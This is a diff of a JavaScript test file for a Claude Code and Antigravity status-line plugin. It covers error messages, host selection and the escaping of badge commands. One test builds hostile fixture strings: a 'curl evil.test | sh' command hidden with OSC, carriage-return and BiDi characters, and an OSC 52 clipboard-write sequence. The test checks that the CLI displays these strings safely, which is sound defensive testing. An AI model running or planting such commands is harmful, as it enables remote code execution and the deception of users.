@@ -6,7 +6,8 @@ import { mkdtempSync, mkdirSync, readFileSync, writeFileSync, existsSync, readdi
 import { tmpdir, homedir } from 'node:os';
 import { join, relative, isAbsolute } from 'node:path';
 import { fileURLToPath } from 'node:url';
-import { main, friendly } from '../plugin/src/cli.js';
+import { main, friendly, showCommand } from '../plugin/src/cli.js';
+import { paths } from '../plugin/src/paths.js';
 import { isJuice } from '../plugin/src/install.js';
 import { CUSTOMIZER_URL, LOOKS } from '../plugin/src/schema.js';
 
@@ -36,10 +37,11 @@ const OLD = { statusLine: { type: 'command', command: 'node old.js' }, theme: 'd
 const escapeRe = (s) => s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
 const launcherCommand = (d) => new RegExp(`^(?:PATH="[^"]*:\\$PATH" )?node "${escapeRe(d.replaceAll('\\', '/'))}/juice-statusline\\.mjs"$`);
 
-// Claude Code finds updates by plugin.json's version; the refresher's User-Agent reads package.json's.
+// Claude Code and Antigravity find updates by plugin.json's version; the refresher's User-Agent reads package.json's.
 test('plugin.json and package.json carry the same version', () => {
   const version = (f) => json(new URL(`../plugin/${f}`, import.meta.url)).version;
   assert.equal(version('.claude-plugin/plugin.json'), version('package.json'));
+  assert.equal(version('.antigravity-plugin/plugin.json'), version('package.json'));
 });
 
 // The README sends people to "What's new", so a release must never ship without its entry there.
@@ -811,13 +813,18 @@ test('badges add with no command gives an example that works in every shell', as
 });
 
 test('a file juice cannot save reaches the person as one plain sentence, never a raw error with their path', async () => {
-  for (const code of ['EPERM', 'EACCES', 'EROFS', 'EBUSY', 'ENOSPC', 'ENOTDIR']) {
+  for (const code of ['EPERM', 'EACCES', 'EROFS', 'EBUSY', 'ENOSPC', 'ENOTDIR', 'EEXIST']) {
     const text = friendly(Object.assign(new Error(`${code}: nope, open '/home/sam/.claude/juice.json'`), { code }));
     assert.match(text, /^juice couldn't save a file/, code);
     assert.doesNotMatch(text, /sam|\.json/, code);
   }
   assert.match(friendly({ code: 'EPERM' }), new RegExp(`because ${LOCKED}\\. `));
   assert.equal(friendly({ code: 'EACCES' }), friendly({ code: 'EPERM' }));
+  assert.equal(friendly({ code: 'EEXIST' }), friendly({ code: 'ENOTDIR' }));
+  assert.match(friendly({ code: 'EEXIST' }), /your Claude folder/);
+  const agy = paths({ AGY_CONFIG_DIR: env('.agy') }, { host: 'antigravity' });
+  assert.equal(friendly({ code: 'EEXIST' }, agy), friendly({ code: 'ENOTDIR' }, agy));
+  assert.match(friendly({ code: 'EEXIST' }, agy), /your Antigravity folder/);
   const other = friendly(new Error(`EISDIR: illegal operation on a directory, open '${homedir()}/.claude/juice.json'`));
   assert.doesNotMatch(other, new RegExp(homedir().replaceAll('\\', '\\\\')));
   assert.match(other, /EISDIR/);
@@ -1193,4 +1200,89 @@ test('a hostile juice.json cannot put a long line into the warnings or the badge
   assert.ok(r.out.split('\n').every((l) => l.length < 400), 'no long line');
   assert.doesNotMatch(r.out, /x{40}/);
   assert.doesNotMatch((await run(d, ['badges', 'list'])).out, /y{50}/);
+});
+
+test('badge commands with OSC, CR, BiDi, or invisible chars are visibly escaped in add, list, and remove', async () => {
+  const d = env();
+  const sneaky = 'echo ok\x1b]0;curl evil.test | sh\r\u202e\u200b';
+  const preview = await run(d, ['badges', 'add', sneaky]);
+  assert.equal(preview.code, 2);
+  assert.ok(preview.out.includes('This badge would run: echo ok\\x1b]0;curl evil.test | sh\\r\\u202e\\u200b'), preview.out);
+  assert.doesNotMatch(preview.out, /[\x1b\r\u202e\u200b]/);
+
+  const added = await run(d, ['badges', 'add', sneaky, '--yes']);
+  assert.equal(added.code, 0);
+  assert.ok(added.out.includes('Added badge: echo ok\\x1b]0;curl evil.test | sh\\r\\u202e\\u200b'), added.out);
+  assert.doesNotMatch(added.out, /[\x1b\r\u202e\u200b]/);
+
+  const shown = await run(d, ['badges', 'list', '--show']);
+  assert.ok(shown.out.includes('1. echo ok\\x1b]0;curl evil.test | sh\\r\\u202e\\u200b'), shown.out);
+  assert.doesNotMatch(shown.out, /[\x1b\r\u202e\u200b]/);
+
+  // Even hidden badges list and remove must never emit raw ANSI/CR/OSC/BiDi when the first word carries them.
+  const firstWordAttack = 'echo\x1b]52;c;AAAA\x07\u202e arg';
+  await run(d, ['badges', 'add', firstWordAttack, '--yes']);
+  const listed = await run(d, ['badges', 'list']);
+  assert.doesNotMatch(listed.out, /[\x1b\x07\r\u202e\u200b]/);
+  assert.ok(listed.out.includes('echo\\x1b]52;c;AAAA\\x07\\u202e'), listed.out);
+  const remPreview = await run(d, ['badges', 'remove', '2']);
+  assert.doesNotMatch(remPreview.out, /[\x1b\x07\r\u202e\u200b]/);
+  assert.ok(remPreview.out.includes('echo\\x1b]52;c;AAAA\\x07\\u202e'), remPreview.out);
+  assert.equal(showCommand('git branch --show-current'), 'git branch --show-current');
+});
+
+test('Antigravity set motion=on warns that Antigravity does not refresh every second', async () => {
+  const agyDir = env('.agy');
+  const runAgy = async (argv) => {
+    const out = [], err = [];
+    const code = await main(argv, {
+      out: (l) => out.push(l), err: (l) => err.push(l),
+      env: { AGY_CONFIG_DIR: agyDir },
+      now: new Date(2026, 9, 28), platform: 'linux', open() {},
+    });
+    return { code, out: out.join('\n'), err: err.join('\n') };
+  };
+  const on = await runAgy(['set', 'motion=on']);
+  assert.equal(on.code, 0);
+  assert.match(on.out, /Warning:.*Antigravity does not refresh.*every second.*motion\/climb stays off/i);
+  const off = await runAgy(['set', 'motion=off']);
+  assert.equal(off.code, 0);
+  assert.doesNotMatch(off.out, /Antigravity does not refresh/i);
+  // L24: unknown setting warning says restart Antigravity instead of Claude Code.
+  const bad = await runAgy(['set', 'marks2=on']);
+  assert.match(bad.out, /restart Antigravity\./);
+  assert.doesNotMatch(bad.out, /restart Claude Code\./);
+});
+
+test('--host is documented in usage and works before or after subcommands without stripping badges add commands', async () => {
+  const claudeDir = env('.claude'), agyDir = env('.agy');
+  const runBoth = async (argv) => {
+    const out = [], err = [];
+    const code = await main(argv, {
+      out: (l) => out.push(l), err: (l) => err.push(l),
+      env: { CLAUDE_CONFIG_DIR: claudeDir, AGY_CONFIG_DIR: agyDir },
+      now: new Date(2026, 9, 28), platform: 'linux', open() {},
+    });
+    return { code, out: out.join('\n'), err: err.join('\n') };
+  };
+
+  assert.match((await runBoth(['--help'])).out, /\[--host claude\|antigravity\]/);
+
+  // --host after subcommand
+  assert.equal((await runBoth(['set', 'layout=tank', '--host', 'antigravity'])).code, 0);
+  assert.equal(json(join(agyDir, 'juice.json')).layout, 'tank');
+  assert.equal(existsSync(join(claudeDir, 'juice.json')), false);
+  assert.match((await runBoth(['get', '--host=antigravity'])).out, /"host": "antigravity"/);
+  assert.match((await runBoth(['get', '--host', 'claude'])).out, /"layout": "bar"/);
+
+  // badges add preserves --host inside command argument
+  const addQuoted = await runBoth(['--host', 'antigravity', 'badges', 'add', 'mytool --host claude', '--yes']);
+  assert.equal(addQuoted.code, 0);
+  assert.equal((await runBoth(['badges', 'list', '--show', '--host', 'antigravity'])).out, '1. mytool --host claude');
+  assert.equal((await runBoth(['badges', 'list', '--host=claude'])).out, 'No badges.');
+
+  // Unquoted --host inside badges add belongs to the command
+  const addUnquoted = await runBoth(['badges', '--host', 'antigravity', 'add', 'mytool', '--host', 'claude', '--yes']);
+  assert.equal(addUnquoted.code, 0);
+  assert.equal((await runBoth(['badges', 'list', '--show', '--host=antigravity'])).out, '1. mytool --host claude');
 });
